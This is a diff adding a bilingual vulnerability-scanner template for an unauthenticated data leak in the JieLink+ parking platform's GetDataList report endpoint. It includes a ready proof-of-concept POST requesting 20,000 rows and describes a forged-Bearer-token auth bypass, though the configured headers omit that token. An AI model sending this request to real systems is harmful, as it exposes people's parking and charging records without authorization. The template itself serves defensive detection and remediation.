@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-jielink-getdatalist-info-leak
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /report/ParkChargeRecord/GetDataList
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: 'page=1&rows=20000'
+    AdditionalParams: ''
+    Remark: 伪造 Bearer test 凭证绕过鉴权，批量拉取停车充电记录数据
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      "rows"
+      "total"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: '7.5'
+Fingerprint: JieLink
+Lang: [java]
+Tags: [info-leak]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JieLink+ 智能终端操作平台 GetDataList 敏感信息泄露
+    Description: |
+      JieLink+ 智能终端操作平台 /report/ParkChargeRecord/GetDataList 等报表接口的鉴权校验
+      可用伪造凭证（Authorization: Bearer test 等占位值）绕过，未授权即可批量拉取
+      停车/充电/出入场记录等业务数据。
+      判定依据（JSON 结构特征）：只有响应为含 "rows"/"total" 分页键的数据列表 JSON 才判定泄露，
+      登录页或错误页不会返回该结构。误报率中等，已按可复核特征收紧。
+      已知边界：需要目标部署了对应报表模块；返回数据量与站点业务量相关。
+    Solution: |
+      修复鉴权中间件对伪造 Bearer 凭证的校验逻辑；报表接口默认拒绝未登录访问。
+  en:
+    Name: JieLink+ Terminal Operation Platform GetDataList Information Disclosure
+    Description: |
+      The /report/ParkChargeRecord/GetDataList reporting endpoint of the JieLink+ platform accepts
+      forged credentials (e.g. Authorization: Bearer test), allowing unauthenticated bulk export of
+      parking/charging/gate records.
+      Detection (JSON structure): a hit requires a paged JSON list containing "rows"/"total" keys,
+      which login or error pages never return; moderate confidence.
+      Known limits: requires the reporting module to be deployed.
+    Solution: |
+      Fix the auth middleware to reject forged Bearer tokens; deny unauthenticated access to
+      reporting endpoints.
